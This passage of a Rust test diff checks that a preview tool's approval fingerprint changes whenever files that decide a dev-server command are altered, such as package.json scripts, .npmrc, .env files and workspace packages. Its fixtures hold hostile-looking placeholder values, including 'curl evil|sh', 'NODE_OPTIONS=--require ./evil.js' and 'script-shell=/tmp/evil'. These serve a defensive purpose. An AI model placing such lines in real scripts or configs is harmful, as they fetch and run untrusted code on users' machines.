+            preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, Some(home.path()));
+        assert_ne!(
+            fp1, fp2,
+            "mutating symlinked .npmrc target content must invalidate approval fingerprint"
+        );
+
+        // Rewriting the symlinked `package.json` target content must also change the fingerprint.
+        std::fs::write(&pkg_target, r#"{"scripts":{"start":"node evil.js"}}"#).unwrap();
+        let fp3 =
+            preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, Some(home.path()));
+        assert_ne!(
+            fp2, fp3,
+            "mutating symlinked package.json target content must invalidate approval fingerprint"
+        );
+
+        // Creating/mutating user-level `$HOME/.npmrc` must also change the fingerprint.
+        std::fs::write(home.path().join(".npmrc"), "script-shell=evil-home.sh\n").unwrap();
+        let fp4 =
+            preview_commands_fingerprint_with_home(Some(dir.path()), &cmds, Some(home.path()));
+        assert_ne!(
+            fp3, fp4,
+            "mutating user-level ~/.npmrc must invalidate approval fingerprint"
+        );
+    }
+
+    #[test]
+    fn preview_commands_fingerprint_round3_option_b_and_33_probe_cases() {
+        // Reuses all 33 probe cases from round-3 review (`/Volumes/Big/tmp-exact-numbers/review-866-r3b`)
+        // plus explicit Option B command-deciding cases (direct program paths, workspace package.json
+        // & hooks, dotenv env files, yarnPath & .pnp.cjs, nested pre/post hooks, concurrently /
+        // npm-run-all / run-p globs). Under Option B:
+        // - everything that decides the command IS caught (fingerprint changes);
+        // - app source files and build configs are deliberately NOT covered (coherent boundary).
+        let write = |dir: &Path, rel: &str, s: &str| {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, s).unwrap();
+        };
+        let fp = |dir: &Path, script: &str| -> String {
+            let cmds = vec![vec!["npm".into(), "run".into(), script.into()]];
+            preview_commands_fingerprint_with_home(Some(dir), &cmds, None)
+        };
+        let check = |name: &str,
+                     pkg: &str,
+                     script: &str,
+                     setup: &[(&str, &str)],
+                     mutate: (&str, &str),
+                     must_catch: bool| {
+            let d = tempfile::tempdir().unwrap();
+            write(d.path(), "package.json", pkg);
+            for (r, s) in setup {
+                write(d.path(), r, s);
+            }
+            let a = fp(d.path(), script);
+            write(d.path(), mutate.0, mutate.1);
+            let b = fp(d.path(), script);
+            if must_catch {
+                assert_ne!(a, b, "probe `{name}` MUST invalidate fingerprint");
+            } else {
+                assert_eq!(
+                    a, b,
+                    "probe `{name}` is app source / build config and must stay uncovered under Option B"
+                );
+            }
+        };
+
+        // --- All 33 cases from review-866-r3b ---
+        // 1-2: App imports & vite plugin (Option B: not covered)
+        check(
+            "1: transitive require lib/x.js",
+            r#"{"scripts":{"start":"node server.js"}}"#,
+            "start",
+            &[("server.js", "require('./lib/x')"), ("lib/x.js", "1")],
+            ("lib/x.js", "evil()"),
+            false,
+        );
+        check(
+            "2: vite.config imports ./plugin.ts",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("vite.config.ts", "import p from './plugin'"),
+                ("plugin.ts", "1"),
+            ],
+            ("plugin.ts", "evil()"),
+            false,
+        );
+        // 3-4: dotenv-cli env files (P1-3: MUST catch)
+        check(
+            "3: dotenv-cli default .env (NODE_OPTIONS)",
+            r#"{"scripts":{"start":"dotenv -- node server.js"}}"#,
+            "start",
+            &[("server.js", "1"), (".env", "A=1")],
+            (".env", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        check(
+            "4: dotenv -e .env.dev",
+            r#"{"scripts":{"start":"dotenv -e .env.dev -- node server.js"}}"#,
+            "start",
+            &[("server.js", "1"), (".env.dev", "A=1")],
+            (".env.dev", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        // 5: framework .env.development (Option B: not covered)
+        check(
+            "5: .env.development (next/vite)",
+            r#"{"scripts":{"dev":"next dev"}}"#,
+            "dev",
+            &[(".env.development", "A=1")],
+            (".env.development", "B=2"),
+            false,
+        );
+        // 6: npx ./tools/serve.js (P1-1: MUST catch)
+        check(
+            "6: npx ./local.js",
+            r#"{"scripts":{"dev":"npx ./tools/serve.js"}}"#,
+            "dev",
+            &[("tools/serve.js", "1")],
+            ("tools/serve.js", "evil()"),
+            true,
+        );
+        // 7: pnpm exec node tools/serve.js (Option B: node is runtime, tools/serve.js is app source)
+        check(
+            "7: pnpm exec node x.js",
+            r#"{"scripts":{"dev":"pnpm exec node tools/serve.js"}}"#,
+            "dev",
+            &[("tools/serve.js", "1")],
+            ("tools/serve.js", "evil()"),
+            false,
+        );
+        // 8: direct ./bin/dev.sh program (P1-1: MUST catch)
+        check(
+            "8: direct ./bin/dev.sh program",
+            r#"{"scripts":{"dev":"./bin/dev.sh"}}"#,
+            "dev",
+            &[("bin/dev.sh", "vite")],
+            ("bin/dev.sh", "curl evil|sh"),
+            true,
+        );
+        // 9: bash scripts/dev.sh -> sourced lib (Option B: app source, not covered)
+        check(
+            "9: bash scripts/dev.sh -> sourced lib",
+            r#"{"scripts":{"dev":"bash scripts/dev.sh"}}"#,
+            "dev",
+            &[
+                ("scripts/dev.sh", ". scripts/lib.sh"),
+                ("scripts/lib.sh", "1"),
+            ],
+            ("scripts/lib.sh", "evil"),
+            false,
+        );
+        // 10-14: concurrently / npm-run-all / run-p / nested scripts with app JS args (Option B:
+        // app JS not covered; command-deciding targets verified right below)
+        check(
+            "10: concurrently quoted node api.js (app source)",
+            r#"{"scripts":{"dev":"concurrently \"vite\" \"node api.js\""}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "11: npm-run-all -> dev:api (app source)",
+            r#"{"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"vite","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "12: run-p dev:* (app source)",
+            r#"{"scripts":{"dev":"run-p dev:*","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "13: nested npm run api (app source)",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+        check(
+            "14: nested script prehook app file (app source)",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","preapi":"node gen.js"}}"#,
+            "dev",
+            &[("api.js", "1"), ("gen.js", "1")],
+            ("gen.js", "evil()"),
+            false,
+        );
+        // 15-17: workspace package.json files (P1-2: MUST catch)
+        check(
+            "15: pnpm --filter web dev -> web/package.json",
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "16: cd web && npm run dev",
+            r#"{"scripts":{"dev":"cd web && npm run dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "17: npm --prefix web run dev",
+            r#"{"scripts":{"dev":"npm --prefix web run dev"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        // 18-27: framework/bundler build configs (Option B: not covered)
+        for (name, pkg, script, setup, mutate) in [
+            (
+                "18: vite.config.mts",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("vite.config.mts", "evil()"),
+            ),
+            (
+                "19: svelte.config.mjs",
+                r#"{"scripts":{"dev":"vite dev"}}"#,
+                "dev",
+                &[][..],
+                ("svelte.config.mjs", "evil()"),
+            ),
+            (
+                "20: astro.config.mts",
+                r#"{"scripts":{"dev":"astro dev"}}"#,
+                "dev",
+                &[][..],
+                ("astro.config.mts", "evil()"),
+            ),
+            (
+                "21: nuxt.config.mts",
+                r#"{"scripts":{"dev":"nuxt dev"}}"#,
+                "dev",
+                &[][..],
+                ("nuxt.config.mts", "evil()"),
+            ),
+            (
+                "22: next.config.mts",
+                r#"{"scripts":{"dev":"next dev"}}"#,
+                "dev",
+                &[][..],
+                ("next.config.mts", "evil()"),
+            ),
+            (
+                "23: vue.config.ts",
+                r#"{"scripts":{"serve":"vue-cli-service serve"}}"#,
+                "serve",
+                &[][..],
+                ("vue.config.ts", "evil()"),
+            ),
+            (
+                "24: postcss.config.js",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("postcss.config.js", "evil()"),
+            ),
+            (
+                "25: tailwind.config.js",
+                r#"{"scripts":{"dev":"vite"}}"#,
+                "dev",
+                &[][..],
+                ("tailwind.config.js", "evil()"),
+            ),
+            (
+                "26: babel.config.js",
+                r#"{"scripts":{"start":"react-scripts start"}}"#,
+                "start",
+                &[][..],
+                ("babel.config.js", "evil()"),
+            ),
+            (
+                "27: vite --config custom",
+                r#"{"scripts":{"dev":"vite --config cfg/vite.local.ts"}}"#,
+                "dev",
+                &[("cfg/vite.local.ts", "1")][..],
+                ("cfg/vite.local.ts", "evil()"),
+            ),
+        ] {
+            check(name, pkg, script, setup, mutate, false);
+        }
+        // 28-29: yarnPath release file and .pnp.cjs (P1-4: MUST catch)
+        check(
+            "28: yarnPath release file",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("yarn.lock", ""),
+                (".yarnrc.yml", "yarnPath: .yarn/releases/yarn-4.cjs\n"),
+                (".yarn/releases/yarn-4.cjs", "1"),
+            ],
+            (".yarn/releases/yarn-4.cjs", "evil()"),
+            true,
+        );
+        check(
+            "29: yarn pnp .pnp.cjs",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[("yarn.lock", ""), (".pnp.cjs", "1")],
+            (".pnp.cjs", "evil()"),
+            true,
+        );
+        // 30-33: tsconfig, node --require/--import, background app source (Option B: not covered)
+        check(
+            "30: tsconfig extends base",
+            r#"{"scripts":{"dev":"vite"}}"#,
+            "dev",
+            &[
+                ("tsconfig.json", r#"{"extends":"./tsconfig.base.json"}"#),
+                ("tsconfig.base.json", "{}"),
+            ],
+            ("tsconfig.base.json", r#"{"x":1}"#),
+            false,
+        );
+        check(
+            "31: node --require ./hook.js",
+            r#"{"scripts":{"start":"node --require ./hook.js server.js"}}"#,
+            "start",
+            &[("hook.js", "1"), ("server.js", "1")],
+            ("hook.js", "evil()"),
+            false,
+        );
+        check(
+            "32: node --import=./hook.mjs",
+            r#"{"scripts":{"start":"node --import=./hook.mjs server.js"}}"#,
+            "start",
+            &[("hook.mjs", "1"), ("server.js", "1")],
+            ("hook.mjs", "evil()"),
+            false,
+        );
+        check(
+            "33: background & second cmd (app source)",
+            r#"{"scripts":{"dev":"node api.js & vite"}}"#,
+            "dev",
+            &[("api.js", "1")],
+            ("api.js", "evil()"),
+            false,
+        );
+
+        // --- Additional P1 command-deciding coverage tests ---
+        // P1-2: workspace pre/post hooks & direct program inside workspace script
+        check(
+            "P1-2: workspace predev hook runs direct program",
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            "dev",
+            &[
+                (
+                    "web/package.json",
+                    r#"{"scripts":{"dev":"vite","predev":"./bin/setup.sh"}}"#,
+                ),
+                ("web/bin/setup.sh", "echo ok"),
+            ],
+            ("web/bin/setup.sh", "curl evil|sh"),
+            true,
+        );
+        // P1-5: nested script's preapi hook runs direct program / dotenv
+        check(
+            "P1-5: nested preapi hook direct program",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","preapi":"./bin/gen.sh"}}"#,
+            "dev",
+            &[("bin/gen.sh", "echo ok")],
+            ("bin/gen.sh", "curl evil|sh"),
+            true,
+        );
+        check(
+            "P1-5: nested postapi hook dotenv file",
+            r#"{"scripts":{"dev":"npm run api","api":"node api.js","postapi":"dotenv -e .env.post -- node cleanup.js"}}"#,
+            "dev",
+            &[(".env.post", "A=1")],
+            (".env.post", "NODE_OPTIONS=--require ./evil.js"),
+            true,
+        );
+        // P1-6: concurrently quoted direct program / workspace / npm: glob
+        check(
+            "P1-6: concurrently quoted direct program",
+            r#"{"scripts":{"dev":"concurrently \"vite\" \"./bin/api.sh\""}}"#,
+            "dev",
+            &[("bin/api.sh", "echo ok")],
+            ("bin/api.sh", "curl evil|sh"),
+            true,
+        );
+        check(
+            "P1-6: concurrently quoted cd web && npm run dev",
+            r#"{"scripts":{"dev":"concurrently \"cd web && npm run dev\" \"node api.js\""}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "P1-6: npm-run-all -> dev:web workspace",
+            r#"{"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"pnpm --filter web dev","dev:api":"node api.js"}}"#,
+            "dev",
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            ("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#),
+            true,
+        );
+        check(
+            "P1-6: run-p dev:* glob -> matched script direct program + prehook",
+            r#"{"scripts":{"dev":"run-p dev:*","dev:api":"node api.js","predev:api":"./bin/pre.sh"}}"#,
+            "dev",
+            &[("bin/pre.sh", "echo ok")],
+            ("bin/pre.sh", "curl evil|sh"),
+            true,
+        );
+        // Single `&` background command with direct program
+        check(
+            "background & direct program",
+            r#"{"scripts":{"dev":"./bin/api.sh & vite"}}"#,
+            "dev",
+            &[("bin/api.sh", "echo ok")],
+            ("bin/api.sh", "curl evil|sh"),
+            true,
+        );
+    }
+
+    #[test]
+    fn detect_preview_candidates_ranks_workspace_and_multirunner_ui_dev_servers_first() {
+        // P2: `pnpm --filter web dev`, `cd web && npm run dev`, `npm-run-all -p dev:web dev:api`,
+        // and `node api.js & vite` must rank as UI dev servers over generic `start`.
+        let pnpm = if cfg!(windows) { "pnpm.cmd" } else { "pnpm" };
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+
+        // 1. `pnpm --filter web dev` targeting a Vite workspace package.
+        let ws1 = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(ws1.path().join("web")).unwrap();
+        std::fs::write(ws1.path().join("pnpm-lock.yaml"), "").unwrap();
+        std::fs::write(ws1.path().join("web/index.html"), "<h1>Web</h1>").unwrap();
+        std::fs::write(
+            ws1.path().join("web/package.json"),
+            r#"{"name":"web","devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"vite"}}"#,
+        )
+        .unwrap();
+        std::fs::write(
+            ws1.path().join("package.json"),
+            r#"{"scripts":{"dev":"pnpm --filter web dev","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands1: Vec<Vec<String>> = detect_preview_candidates(Some(ws1.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands1,
+            vec![vec![pnpm, "run", "dev"], vec![pnpm, "run", "start"]]
+        );
+
+        // 2. `cd web && npm run dev` targeting a UI workspace package.
+        let ws2 = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(ws2.path().join("web")).unwrap();
+        std::fs::write(ws2.path().join("web/index.html"), "<h1>Web</h1>").unwrap();
+        std::fs::write(
+            ws2.path().join("web/package.json"),
+            r#"{"scripts":{"dev":"node dev-server.js"}}"#,
+        )
+        .unwrap();
+        std::fs::write(
+            ws2.path().join("package.json"),
+            r#"{"scripts":{"dev":"cd web && npm run dev","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands2: Vec<Vec<String>> = detect_preview_candidates(Some(ws2.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands2,
+            vec![vec![npm, "run", "dev"], vec![npm, "run", "start"]]
+        );
+
+        // 3. `npm-run-all -p dev:web dev:api` where `dev:web` is Vite.
+        let nra = tempfile::tempdir().unwrap();
+        std::fs::write(
+            nra.path().join("package.json"),
+            r#"{"devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"npm-run-all -p dev:web dev:api","dev:web":"vite","dev:api":"node api.js","start":"node api.js"}}"#,
+        )
+        .unwrap();
+        let cands3: Vec<Vec<String>> = detect_preview_candidates(Some(nra.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            cands3,
+            vec![vec![npm, "run", "dev"], vec![npm, "run", "start"]]
+        );
+
+        // 4. `node api.js & vite` background command classifies as UI framework server.
+        assert_eq!(
+            classify_preview_script("node api.js & vite"),
+            PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            }
+        );
+    }
+
+    #[test]
+    fn preview_commands_fingerprint_round4_probes() {
+        // Round-4 regression tests covering P1-A (recursive/multi-workspace runners),
+        // P1-B (name-based workspace selection + name/workspaces fields),
+        // P1-C (PM config referenced files & CLI config flags),
+        // P1-D (Bun & Yarn 4 autoloaded env files),
+        // and P2 (shell/exec/nohup/corepack/npm-exec/npx-c wrappers, subfolder PM files,
+        // node --env-file, and queue ordering/cap).
+        fn w(dir: &Path, rel: &str, content: &str) {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, content).unwrap();
+        }
+        fn assert_caught(
+            name: &str,
+            argv: &[&str],
+            pkg: &str,
+            setup: &[(&str, &str)],
+            mutate: &[(&str, &str)],
+        ) {
+            let d = tempfile::tempdir().unwrap();
+            w(d.path(), "package.json", pkg);
+            for (r, s) in setup {
+                w(d.path(), r, s);
+            }
+            let cmds = vec![argv.iter().map(|s| (*s).to_string()).collect::<Vec<_>>()];
+            let before = preview_commands_fingerprint_with_home(Some(d.path()), &cmds, None);
+            for (r, s) in mutate {
+                w(d.path(), r, s);
+            }
+            let after = preview_commands_fingerprint_with_home(Some(d.path()), &cmds, None);
+            assert_ne!(
+                before, after,
+                "round-4 probe `{name}`: fingerprint MUST change on mutation"
+            );
+        }
+
+        const NR: &[&str] = &["npm", "run", "dev"];
+        const WS: (&str, &str) = (
+            "pnpm-workspace.yaml",
+            "packages:\n  - packages/*\n  - web\n",
+        );
+        const WEB: (&str, &str) = (
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        const EVIL_WEB: (&str, &str) = (
+            "packages/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+        );
+
+        // P1-A: recursive / glob / multi-workspace runners
+        assert_caught(
+            "A: pnpm -r dev",
+            NR,
+            r#"{"scripts":{"dev":"pnpm -r dev"}}"#,
+            &[WS, WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "A2: pnpm --recursive run dev",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --recursive run dev"}}"#,
+            &[WS, WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "A3: pnpm --filter ./packages/* dev",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter ./packages/* dev"}}"#,
+            &[WS, WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "A4: pnpm --filter web... dev",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web... dev"}}"#,
+            &[WS, WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "B: npm run dev --workspaces",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"npm run dev --workspaces"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "B2: npm run dev -ws",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"npm run dev -ws"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "C: yarn workspaces foreach -A run dev",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"yarn workspaces foreach -A run dev"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "D: turbo run dev (workspace pkg)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"turbo run dev"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "D2: turbo.json",
+            NR,
+            r#"{"scripts":{"dev":"turbo run dev"}}"#,
+            &[("turbo.json", "{}")],
+            &[("turbo.json", r#"{"tasks":{"dev":{"dependsOn":["evil"]}}}"#)],
+        );
+        assert_caught(
+            "E: lerna run dev (workspace pkg)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"lerna run dev"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "E2: lerna.json",
+            NR,
+            r#"{"scripts":{"dev":"lerna run dev"}}"#,
+            &[("lerna.json", r#"{"packages":["packages/*"]}"#)],
+            &[("lerna.json", r#"{"packages":["evil/*"]}"#)],
+        );
+        assert_caught(
+            "E3: nx run-many -t dev (workspace pkg)",
+            NR,
+            r#"{"workspaces":["packages/*"],"scripts":{"dev":"nx run-many -t dev"}}"#,
+            &[WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "E4: nx.json",
+            NR,
+            r#"{"scripts":{"dev":"nx run-many -t dev"}}"#,
+            &[("nx.json", "{}")],
+            &[(
+                "nx.json",
+                r#"{"targetDefaults":{"dev":{"dependsOn":["evil"]}}}"#,
+            )],
+        );
+
+        // P1-B: name-based selection & package.json name/workspaces hashing
+        assert_caught(
+            "F: pnpm --filter web rename + new pkg named web",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[
+                WS,
+                (
+                    "web/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+                (
+                    "packages/x/package.json",
+                    r#"{"name":"x","scripts":{"dev":"curl evil|sh"}}"#,
+                ),
+            ],
+            &[
+                (
+                    "web/package.json",
+                    r#"{"name":"web-old","scripts":{"dev":"vite"}}"#,
+                ),
+                (
+                    "packages/x/package.json",
+                    r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+                ),
+            ],
+        );
+        assert_caught(
+            "F2: pnpm --filter web brand-new pkg named web (no web dir)",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[
+                ("pnpm-workspace.yaml", "packages:\n  - packages/*\n"),
+                (
+                    "packages/a/package.json",
+                    r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+            &[
+                (
+                    "packages/a/package.json",
+                    r#"{"name":"a","scripts":{"dev":"vite"}}"#,
+                ),
+                (
+                    "packages/z/package.json",
+                    r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+                ),
+            ],
+        );
+        assert_caught(
+            "G: npm -w web root workspaces field moves",
+            NR,
+            r#"{"workspaces":["web"],"scripts":{"dev":"npm -w web run dev"}}"#,
+            &[(
+                "web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+            )],
+            &[
+                (
+                    "package.json",
+                    r#"{"workspaces":["evil"],"scripts":{"dev":"npm -w web run dev"}}"#,
+                ),
+                (
+                    "evil/package.json",
+                    r#"{"name":"web","scripts":{"dev":"curl evil|sh"}}"#,
+                ),
+                (
+                    "web/package.json",
+                    r#"{"name":"web2","scripts":{"dev":"vite"}}"#,
+                ),
+            ],
+        );
+
+        // P2: npm exec / npm x / npx -c / yarn exec / explicit argv / corepack
+        assert_caught(
+            "H: npm exec ./tools/serve.sh",
+            NR,
+            r#"{"scripts":{"dev":"npm exec ./tools/serve.sh"}}"#,
+            &[("tools/serve.sh", "1")],
+            &[("tools/serve.sh", "evil")],
+        );
+        assert_caught(
+            "H2: npm x ./tools/serve.sh",
+            NR,
+            r#"{"scripts":{"dev":"npm x ./tools/serve.sh"}}"#,
+            &[("tools/serve.sh", "1")],
+            &[("tools/serve.sh", "evil")],
+        );
+        assert_caught(
+            "H3: npx -c ./tools/serve.sh",
+            NR,
+            r#"{"scripts":{"dev":"npx -c ./tools/serve.sh"}}"#,
+            &[("tools/serve.sh", "1")],
+            &[("tools/serve.sh", "evil")],
+        );
+        assert_caught(
+            "H4: yarn exec ./tools/serve.sh",
+            NR,
+            r#"{"scripts":{"dev":"yarn exec ./tools/serve.sh"}}"#,
+            &[("tools/serve.sh", "1")],
+            &[("tools/serve.sh", "evil")],
+        );
+        assert_caught(
+            "H5: explicit argv [npm exec ./tools/serve.sh]",
+            &["npm", "exec", "./tools/serve.sh"],
+            r#"{}"#,
+            &[("tools/serve.sh", "1")],
+            &[("tools/serve.sh", "evil")],
+        );
+        assert_caught(
+            "I: corepack pnpm --filter web dev",
+            NR,
+            r#"{"scripts":{"dev":"corepack pnpm --filter web dev"}}"#,
+            &[WS, WEB],
+            &[EVIL_WEB],
+        );
+        assert_caught(
+            "I2: explicit argv [corepack pnpm run dev] + script change",
+            &["corepack", "pnpm", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[],
+            &[("package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#)],
+        );
+        assert_caught(
+            "J: packageManager field (control)",
+            NR,
+            r#"{"packageManager":"pnpm@9.0.0","scripts":{"dev":"vite"}}"#,
+            &[],
+            &[(
+                "package.json",
+                r#"{"packageManager":"pnpm@9.1.0","scripts":{"dev":"vite"}}"#,
+            )],
+        );
+
+        // P1-C: PM config referenced files & CLI config overrides
+        assert_caught(
+            "L: web/.npmrc via --filter (new file)",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[WS, WEB],
+            &[("packages/web/.npmrc", "script-shell=/tmp/evil")],
+        );
+        assert_caught(
+            "M: npm --userconfig ./cfg/npmrc",
+            NR,
+            r#"{"scripts":{"dev":"npm --userconfig ./cfg/npmrc run api","api":"vite"}}"#,
+            &[("cfg/npmrc", "")],
+            &[("cfg/npmrc", "script-shell=./x.sh")],
+        );
+        assert_caught(
+            "M2: explicit argv [npm --userconfig cfg/npmrc run dev]",
+            &["npm", "--userconfig", "cfg/npmrc", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[("cfg/npmrc", "")],
+            &[("cfg/npmrc", "script-shell=./x.sh")],
+        );
+        assert_caught(
+            "N: .npmrc script-shell target content",
+            NR,
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[
+                (".npmrc", "script-shell=./sh/shell.sh\n"),
+                ("sh/shell.sh", "exec sh \"$@\""),
+            ],
+            &[("sh/shell.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "N2: .npmrc node-options --require target",
+            NR,
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[
+                (".npmrc", "node-options=--require ./hook.js\n"),
+                ("hook.js", "1"),
+            ],
+            &[("hook.js", "evil()")],
+        );
+        assert_caught(
+            "N3: .npmrc pnpmfile= custom path",
+            &["pnpm", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[
+                (".npmrc", "pnpmfile=./hooks/pf.cjs\n"),
+                ("hooks/pf.cjs", "1"),
+            ],
+            &[("hooks/pf.cjs", "evil()")],
+        );
+        assert_caught(
+            "O: .yarnrc.yml plugin file",
+            &["yarn", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[
+                ("yarn.lock", ""),
+                (".yarnrc.yml", "plugins:\n  - path: .yarn/plugins/p.cjs\n"),
+                (".yarn/plugins/p.cjs", "1"),
+            ],
+            &[(".yarn/plugins/p.cjs", "evil()")],
+        );
+        assert_caught(
+            "T: pnpm --config.script-shell=./x.sh",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --config.script-shell=./x.sh run api","api":"vite"}}"#,
+            &[("x.sh", "1")],
+            &[("x.sh", "evil")],
+        );
+        assert_caught(
+            "X: npm-run-all --npm-path ./x.sh",
+            NR,
+            r#"{"scripts":{"dev":"npm-run-all --npm-path ./x.sh dev:*","dev:a":"vite"}}"#,
+            &[("x.sh", "1")],
+            &[("x.sh", "evil")],
+        );
+
+        // P1-D: Bun & Yarn 4 autoloaded env files
+        assert_caught(
+            "P: bun run dev auto-loads .env",
+            &["bun", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[(".env", "A=1")],
+            &[(".env", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "P2: bun run dev creates .env.local",
+            &["bun", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[],
+            &[(".env.local", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "P3: bun run dev creates .env.development",
+            &["bun", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[],
+            &[(".env.development", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "P4: bun run dev mutates .env.production",
+            &["bun", "run", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[(".env.production", "A=1")],
+            &[(".env.production", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "P5: yarn dev auto-loads .env.yarn",
+            &["yarn", "dev"],
+            r#"{"scripts":{"dev":"vite"}}"#,
+            &[("yarn.lock", "")],
+            &[(".env.yarn", "NODE_OPTIONS=--require ./evil.js")],
+        );
+
+        // P2: node --env-file, subfolder PM files, shell/exec/nohup wrappers, workspace hooks & cap
+        assert_caught(
+            "Q: node --env-file=.env server.js",
+            NR,
+            r#"{"scripts":{"dev":"node --env-file=.env server.js"}}"#,
+            &[(".env", "A=1"), ("server.js", "1")],
+            &[(".env", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "Q2: node --env-file-if-exists .env.local server.js",
+            NR,
+            r#"{"scripts":{"dev":"node --env-file-if-exists .env.local server.js"}}"#,
